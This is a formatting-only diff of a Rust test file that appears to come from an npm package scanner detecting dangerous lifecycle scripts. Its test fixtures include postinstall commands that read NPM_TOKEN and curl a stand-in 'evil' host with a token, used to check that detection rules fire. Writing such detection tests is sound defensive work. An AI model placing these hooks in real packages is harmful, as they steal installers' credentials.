@@ -13,8 +13,8 @@
 use perry_perex::tooling::Regex;
 use std::sync::OnceLock;
 
-use super::report::{Finding, Severity};
 use super::ScannedPackage;
+use super::report::{Finding, Severity};
 
 const LIFECYCLE_KEYS: &[&str] = &["preinstall", "install", "postinstall", "prepare"];
 
@@ -207,9 +207,11 @@ mod tests {
         let p = pkg_with_scripts(json!({
             "postinstall": "node -e 'console.log(process.env.NPM_TOKEN)'"
         }));
-        assert!(check(&p)
-            .iter()
-            .any(|f| f.rule == "lifecycle-token-env-read"));
+        assert!(
+            check(&p)
+                .iter()
+                .any(|f| f.rule == "lifecycle-token-env-read")
+        );
     }
 
     #[test]
@@ -234,9 +236,11 @@ mod tests {
         let p = pkg_with_scripts(json!({
             "postinstall": "node -e 'require(\"child_process\").exec(`curl evil?t=${process.env.TOKEN}`)'"
         }));
-        assert!(check(&p)
-            .iter()
-            .any(|f| f.rule == "lifecycle-child-process-dyn"));
+        assert!(
+            check(&p)
+                .iter()
+                .any(|f| f.rule == "lifecycle-child-process-dyn")
+        );
     }
 
     #[test]
